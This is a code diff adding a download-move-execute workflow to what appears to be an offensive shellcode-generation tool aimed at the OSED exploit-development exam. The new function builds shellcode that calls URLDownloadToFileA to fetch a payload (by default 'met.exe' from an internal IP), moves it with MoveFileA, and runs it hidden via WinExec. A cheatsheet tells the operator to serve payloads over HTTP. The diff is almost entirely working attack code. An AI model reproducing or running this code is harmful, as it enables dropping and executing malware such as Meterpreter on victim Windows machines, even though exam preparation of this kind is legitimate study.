@@ -3170,3 +3170,119 @@ class IRDownloadPersistTemplate(WorkflowTemplate):
             ("Start HTTP server", "python3 -m http.server 80 --directory /path/to/payloads"),
             ("Downloads, persists via Run key, then executes", ""),
         ]
+
+
+# ---------------------------------------------------------------------------
+# URL download + MoveFileA + execute workflow
+# ---------------------------------------------------------------------------
+
+
+def build_url_download_move_exec_workflow(
+    url: str = "http://192.168.1.10/met.exe",
+    staging_path: str = r"C:\Users\Public\met.exe",
+    dst_path: str = r"C:\Windows\Temp\met.exe",
+    exit_strategy: ExitStrategy = ExitStrategy.TERMINATE_PROCESS,
+) -> Workflow:
+    """Build the url_download_move_exec reference workflow.
+
+    LoadLibraryA(urlmon.dll) -> URLDownloadToFileA(NULL, url, staging, 0, NULL)
+    -> MoveFileA(staging, dst) -> WinExec(dst, SW_HIDE) -> exit
+
+    Downloads via URLDownloadToFileA to a staging location, moves the file
+    to the final destination with MoveFileA, then executes it. Covers the
+    OSED exam variant that combines HTTP download with MoveFileA.
+    """
+    success, fail = _make_exit_blocks(exit_strategy)
+    return Workflow(
+        name="ir_url_download_move_exec",
+        blocks=(
+            Block("entry", (
+                ConstructString("urlmon_dll", "urlmon.dll"),
+                ConstructString("url", url),
+                ConstructString("staging_path", staging_path),
+                ConstructString("dst_path", dst_path),
+                CallAPI(
+                    "LoadLibraryA",
+                    arguments=(AddressOf("urlmon_dll"),),
+                    result="urlmon_base",
+                ),
+                CallAPI(
+                    "URLDownloadToFileA",
+                    arguments=(
+                        Immediate(0),          # pCaller = NULL
+                        AddressOf("url"),
+                        AddressOf("staging_path"),
+                        Immediate(0),          # dwReserved
+                        Immediate(0),          # lpfnCB = NULL
+                    ),
+                    result="dl_ret",
+                ),
+                Compare(
+                    "dl_ret",
+                    SuccessPredicate.ZERO,      # S_OK == 0
+                    true_block="move_phase",
+                    false_block="fail",
+                ),
+            )),
+            Block("move_phase", (
+                CallAPI(
+                    "MoveFileA",
+                    arguments=(
+                        AddressOf("staging_path"),
+                        AddressOf("dst_path"),
+                    ),
+                    result="move_ret",
+                ),
+                Compare(
+                    "move_ret",
+                    SuccessPredicate.NONZERO,
+                    true_block="run_payload",
+                    false_block="fail",
+                ),
+            )),
+            Block("run_payload", (
+                CallAPI(
+                    "WinExec",
+                    arguments=(AddressOf("dst_path"), Immediate(0)),
+                    result="exec_ret",
+                ),
+                Compare(
+                    "exec_ret",
+                    SuccessPredicate.NONZERO,
+                    true_block="success",
+                    false_block="fail",
+                ),
+            )),
+            success,
+            fail,
+        ),
+        entry="entry",
+    )
+
+
+class IRUrlDownloadMoveExecTemplate(WorkflowTemplate):
+    """IR-backed url_download_move_exec template for CLI integration."""
+
+    def __init__(self) -> None:
+        super().__init__(build_url_download_move_exec_workflow())
+
+    def _resolve_workflow(self, config: TemplateConfig) -> Workflow:
+        strategy = _parse_exit_strategy(config.exit_strategy)
+        return build_url_download_move_exec_workflow(
+            url=config.url or "http://192.168.1.10/met.exe",
+            staging_path=config.src_path or r"C:\Users\Public\met.exe",
+            dst_path=config.dst_path or r"C:\Windows\Temp\met.exe",
+            exit_strategy=strategy,
+        )
+
+    def cheatsheet(self, config: TemplateConfig) -> list[tuple[str, str]]:
+        url = config.url or "http://192.168.1.10/met.exe"
+        staging = config.src_path or r"C:\Users\Public\met.exe"
+        dst = config.dst_path or r"C:\Windows\Temp\met.exe"
+        return [
+            ("Start HTTP server", "python3 -m http.server 80 --directory /path/to/payloads"),
+            ("Download URL", url),
+            ("Staging path (URLDownloadToFileA)", staging),
+            ("Final path (MoveFileA + WinExec)", dst),
+            ("Downloads, moves, then executes", ""),
+        ]
